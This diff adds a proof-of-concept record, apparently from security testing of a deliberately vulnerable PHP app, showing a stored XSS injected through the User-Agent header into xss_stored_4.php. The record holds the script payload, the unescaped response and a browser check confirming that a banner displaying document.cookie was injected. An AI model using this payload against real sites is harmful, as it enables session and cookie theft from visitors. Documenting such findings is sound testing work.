@@ -1,0 +1,18 @@
+V6: Stored XSS (User-Agent), xss_stored_4.php
+
+REQUEST
+GET /xss_stored_4.php  (attacker session)
+User-Agent: <script>document.body.insertAdjacentHTML('afterbegin','<div style=background:#b00020;color:#fff;font:bold 18px monospace;padding:12px>V6 executed on '+location.host+' | document.cookie = '+document.cookie+'</div>')</script>
+
+GET /xss_stored_4.php  (victim session, User-Agent: Mozilla/5.0 (X11; Linux x86_64) bpz-rgr-tests)
+
+RESPONSE
+HTTP 200
+X-Powered-By: PHP/5.5.9-1ubuntu4.14
+Content-Type: text/html
+
+RESPONSE EXCERPT
+<td><script>document.body.insertAdjacentHTML('afterbegin','<div style=background:#b00020;color:#fff;font:bold 18px monospace;padding:12px>V6 executed on '+location.host+' | document.cookie = '+document.cookie+'</div>')</script></td>
+
+BROWSER
+banner injected: True
